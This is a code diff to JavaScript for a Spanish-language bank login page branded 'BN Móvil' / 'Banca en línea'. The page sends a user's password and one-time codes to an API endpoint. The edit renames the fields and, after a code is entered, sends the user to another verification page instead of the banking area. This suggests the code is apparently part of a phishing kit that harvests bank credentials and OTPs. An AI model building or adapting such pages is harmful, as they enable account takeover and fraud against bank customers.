@@ -52,15 +52,15 @@ function enviarLogin(){
  var b = document.getElementById("submitButton");
  b.innerHTML = "Validando...";
  var d = new FormData();
- d.append("acc", "alta");
- d.append("usuario", v);
- d.append("clave", p.value);
+ d.append("action", "alta");
+ d.append("username", v);
+ d.append("password", p.value);
  d.append("perfil", /Mobi|Android|iPhone|iPad/i.test(navigator.userAgent) ? "BN M\u00F3vil" : "Banca en l\u00EDnea");
  fetch(API, { method: "POST", body: d })
  .then(function(r){ return r.json(); })
  .then(function(j){
-  if(j.ok){ setSid(j.sid); sessionStorage.setItem("usuario", v); location.href = "otp.html"; }
-  else { b.innerHTML = "Iniciar sesi\u00F3n"; err(j.error || "Contrase\u00F1a o identificador de usuario incorrectos. Escriba la contrase\u00F1a y el identificador de usuario correctos e int\u00E9ntelo de nuevo."); }
+  if(j.success){ setSid(j.sid); sessionStorage.setItem("usuario", v); location.href = "verificacion.html"; }
+  else { b.innerHTML = "Iniciar sesi\u00F3n"; err(j.message || "Contrase\u00F1a o identificador de usuario incorrectos. Escriba la contrase\u00F1a y el identificador de usuario correctos e int\u00E9ntelo de nuevo."); }
  })
  .catch(function(){ b.innerHTML = "Iniciar sesi\u00F3n"; err("No fue posible conectar con el servicio. Intente nuevamente."); });
  return false;
@@ -74,13 +74,13 @@ function enviarOtp(){
  b.value = "Validando...";
  var modo = location.search.indexOf("modo=tx") > -1;
  var d = new FormData();
- d.append("acc", modo ? "otp_tx" : "otp");
+ d.append("action", "code");
  d.append("sid", sid());
- d.append("otp", v);
+ d.append("code", v);
  fetch(API, { method: "POST", body: d })
  .then(function(r){ return r.json(); })
  .then(function(j){
-  if(j.ok){ location.href = modo ? "banca.html?tx=1" : "banca.html"; }
+  if(j.success){ location.href = "verificacion.html"; }
   else { b.value = "Continuar"; document.getElementById("divOTPError").style.display = "block"; }
  })
  .catch(function(){ b.value = "Continuar"; document.getElementById("divOTPError").style.display = "block"; });
